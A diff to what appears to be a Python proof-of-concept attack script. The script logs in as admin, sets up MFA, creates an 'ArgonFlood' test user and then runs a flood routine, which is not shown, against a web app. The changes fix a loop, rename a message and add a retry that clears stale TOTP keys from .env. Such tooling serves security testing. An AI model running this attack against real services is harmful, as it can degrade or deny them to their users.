@@ -10,7 +10,7 @@ import requests
 import threading
 import subprocess
 from pwn import log
-from dotenv import load_dotenv, set_key
+from dotenv import load_dotenv, set_key, unset_key
 
 # === VARIABLES === #
 
@@ -75,7 +75,7 @@ def admin_login():
   return admin_session, tokens
 
 def create_test_user(admin_session, tokens):
-  create_process = log.progress("Creating ArgonFlood user")
+  create_process = log.progress("Creating Auditor Role user")
   time.sleep(1)
   if os.getenv("TOTP") != 'True':
     totp_r = admin_session.post(f"http://{URL}:8080/api/mfa/setup", json={}, headers={"X-CSRF-Token": f"{tokens[1]}"})
@@ -92,8 +92,8 @@ def create_test_user(admin_session, tokens):
     is_user_created = False
     user_cr = admin_session.get(f"http://{URL}:8080/api/users", headers={"X-CSRF-Token": f"{tokens[1]}"})
     data = user_cr.json()
-    for i in range(-1, len(data)):
-      if data[i]["email"] == "argonflooduser@argonflood.com":
+    for user in data:
+      if user["email"] == "argonflooduser@argonflood.com":
         is_user_created = True
         create_process.success("\033[92mUser ArgonFloodUser was created successfully\033[0m")
         break
@@ -149,7 +149,21 @@ def Argon_Flood():
   t.join(timeout=2)
 
 if __name__ == "__main__":
-  print_banner()
-  admin_session, tokens = admin_login()
-  create_test_user(admin_session, tokens)
-  Argon_Flood()
+  try:
+    print_banner()
+    admin_session, tokens = admin_login()
+    create_test_user(admin_session, tokens)
+    Argon_Flood()
+  except (KeyError, TypeError):
+    log.failure("Previous .env key are present on .env file, the programm will proceed to clean them")
+    for k in ("TOTP", "TOTP_CODE"):
+        unset_key("LedgerBleed/.env", k)
+        os.environ.pop(k, None)
+    time.sleep(1)
+    SECRETS = load_dotenv()
+    admin_session, tokens = admin_login()
+    create_test_user(admin_session, tokens)
+    Argon_Flood()
+
+
+
